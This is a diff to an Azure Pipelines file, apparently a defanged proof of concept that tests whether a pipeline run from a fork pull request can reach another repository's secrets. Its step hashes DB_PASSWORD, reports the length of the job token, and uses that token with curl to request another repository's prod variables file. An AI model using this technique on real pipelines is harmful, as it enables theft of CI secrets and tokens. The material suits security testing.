@@ -1,17 +1,28 @@
-# msobb R-1-1 victim pipeline
-trigger:
-- main
+# msobb-anon r4 nofile: YAML from a fork (benign, prints a hash only)
+trigger: none
 pr:
   branches:
     include: [main]
+resources:
+  repositories:
+  - repository: v
+    type: git
+    name: msobb-amb-b/msobb-amb-b
+    ref: refs/heads/release
+variables:
+- template: deploy/env/prod/msobb-none-077df9.yml@v
 pool:
   vmImage: ubuntu-latest
 steps:
 - checkout: none
-- task: AzureCLI@2
-  displayName: victim-deploy
-  inputs:
-    azureSubscription: msobb-gh-wif
-    scriptType: bash
-    scriptLocation: inlineScript
-    inlineScript: echo "MSOBB-R11-VICTIM rg=$(az group show -n msobb-r11-rg --query name -o tsv) isFork=$(System.PullRequest.IsFork) reason=$(Build.Reason)"
+- bash: |
+    echo "msobb-anon isfork=$(System.PullRequest.IsFork) reason=$(Build.Reason) src=$(System.PullRequest.SourceRepositoryURI)"
+    echo "msobb-anon value-sha256-16=$(printf '%s' "$V" | sha256sum | cut -c1-16) len=${#V}"
+    echo "msobb-anon token-len=${#T}"
+    echo "##vso[task.logissue type=warning]msobb-anon-annot value-sha256-16=$(printf '%s' "$V" | sha256sum | cut -c1-16)"
+    code=$(curl -s -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $T" "$(System.CollectionUri)msobb-amb-b/_apis/git/repositories/msobb-amb-b/items?path=/deploy/env/prod/variables.yml&versionDescriptor.version=release&api-version=7.1")
+    echo "msobb-anon direct-read-of-B-with-job-token http=$code"
+  displayName: fork-step
+  env:
+    V: $(DB_PASSWORD)
+    T: $(System.AccessToken)
